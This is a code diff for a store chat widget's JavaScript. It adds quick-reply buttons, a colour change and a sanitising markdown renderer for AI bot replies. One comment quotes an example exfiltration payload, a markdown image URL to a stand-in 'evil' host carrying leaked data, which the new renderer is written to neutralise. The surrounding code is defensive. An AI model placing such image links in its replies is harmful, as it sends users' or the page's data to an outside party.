@@ -22,7 +22,10 @@ window.chatWidget.load = async function (chatWidgetConfig) {
         logo: data.logo,
         starterMessage: data.starter_message,
         theme: data.header_color ? { header: data.header_color } : {},
-        fallback: { email: data.fallback_email },
+        quickReplies: data.quick_replies || [],
+        fallback: data.fallback || {},
+        preview: chatWidgetConfig.preview,
+        sessionId: chatWidgetConfig.sessionId,
       };
     } catch (e) {
       console.error("Chat settings fetch failed:", e);
@@ -32,7 +35,7 @@ window.chatWidget.load = async function (chatWidgetConfig) {
   // Header text color is picked automatically from the brand color, so any
   // theme.headerText passed in (or stored in chatbot_config) is ignored.
   chatWidgetConfig.theme = Object.assign({
-    header: '#2563EB',
+    header: '#17736F',
     secondary: '#E5E7EB',
     backgroundAndTextColor: { background: '#F8FAFC', text: '#0F172A', secondary: '#E5E7EB' },
     userMessageBg: '#D4D4D8',
@@ -68,7 +71,7 @@ window.chatWidget.load = async function (chatWidgetConfig) {
     const style = document.createElement("style");
     style.innerHTML = `
     #chat-widget-container {
-      --cw-brand: #2563EB;
+      --cw-brand: #17736F;
       --cw-on: #FFFFFF;
       position: fixed;
       bottom: 20px;
@@ -802,7 +805,15 @@ ${CHAT_ICON_SVG}
       }
       if (starterElement) {
         starterElement.querySelector(".chat-message-bot").innerHTML = renderMarkdown(starterText());
+        showQuickReplies();
       }
+    }
+
+    // The owner's quick-reply buttons, under the welcome message until the shopper's first message.
+    function showQuickReplies() {
+      chatMessages.querySelectorAll(".chat-quick").forEach(function (el) { el.remove(); });
+      const options = (chatWidgetConfig.quickReplies || []).filter(Boolean);
+      if (options.length && !chatMessages.querySelector(".is-user")) showChoices({ options: options, quick: true });
     }
 
     function starterText() {
@@ -890,7 +901,7 @@ ${CHAT_ICON_SVG}
       if (starterMessageShown) return;
       starterMessageShown = true;
       starterTimer = setTimeout(function () {
-        reply(starterText()).then(function (el) { starterElement = el; });
+        reply(starterText()).then(function (el) { starterElement = el; showQuickReplies(); });
       }, 1200);
     }
 
@@ -1356,9 +1367,9 @@ ${CHAT_ICON_SVG}
 
     // Options the AI offered (offer_choices): click one, or tick several and press Send, instead of typing.
     function showChoices(choices) {
-      if (!choices || !choices.options || choices.options.length < 2) return;
+      if (!choices || !choices.options || choices.options.length < (choices.quick ? 1 : 2)) return;
       const box = document.createElement("div");
-      box.className = "chat-choices";
+      box.className = "chat-choices" + (choices.quick ? " chat-quick" : "");
       box.setAttribute("role", "group");
       box.setAttribute("aria-label", choices.multiple ? "Choose one or more" : "Choose an option");
       let send = null;
@@ -1407,6 +1418,38 @@ ${CHAT_ICON_SVG}
       sendMessageToApi(message);
     }
 
+
+    // Markdown for bot replies: marked.min.js is served next to this file. Raw HTML is escaped first and only
+    // http(s)/mailto/tel links are kept, so a reply can't inject markup into the store's page.
+    let markedLoadPromise = null;
+    function ensureMarkedLoaded() {
+      if (window.marked) return Promise.resolve();
+      if (!markedLoadPromise) {
+        markedLoadPromise = new Promise(function (resolve, reject) {
+          const script = document.createElement("script");
+          script.src = API_BASE + "/marked.min.js";
+          script.onload = resolve;
+          script.onerror = function (e) { markedLoadPromise = null; reject(e); };
+          document.head.appendChild(script);
+        });
+      }
+      return markedLoadPromise;
+    }
+    function renderMarkdown(text) {
+      const safe = escapeHtml(text);
+      if (!window.marked) return safe.replace(/\*\*([^*]+)\*\*/g, "<strong>$1</strong>").replace(/\n/g, "<br>");
+      // A <template> is inert: nothing in it loads, so a reply's ![](https://evil/?leak=…) never fires a request.
+      const box = document.createElement("template");
+      box.innerHTML = window.marked.parse(safe);
+      box.content.querySelectorAll("img").forEach(function (img) { img.replaceWith(img.getAttribute("alt") || ""); });
+      box.content.querySelectorAll("iframe,video,audio,source,object,embed,link,style,picture,track").forEach(function (el) { el.remove(); });
+      box.content.querySelectorAll("a").forEach(function (a) {
+        if (!/^(https?:|mailto:|tel:)/i.test(a.getAttribute("href") || "")) a.removeAttribute("href");
+        a.target = "_blank";
+        a.rel = "noopener";
+      });
+      return box.innerHTML;
+    }
 
     // Bot (or, with agentName, a team member's) message.
     async function reply(message, createdAt, agentName) {
@@ -1500,7 +1543,7 @@ ${CHAT_ICON_SVG}
       // Sites that change pages without a reload: wait for the new page's title.
       setTimeout(function () { if (pageUrl() !== trackedUrl) trackPage(); }, 300);
     }
-    if (chatWidgetConfig.track && deviceId) { // off: no visitor tracking in Shopify Chat
+    if (chatWidgetConfig.track && deviceId) { // off: no visitor tracking in Querient
       ["pushState", "replaceState"].forEach(function (name) {
         const original = history[name];
         history[name] = function () { const result = original.apply(this, arguments); onNavigate(); return result; };
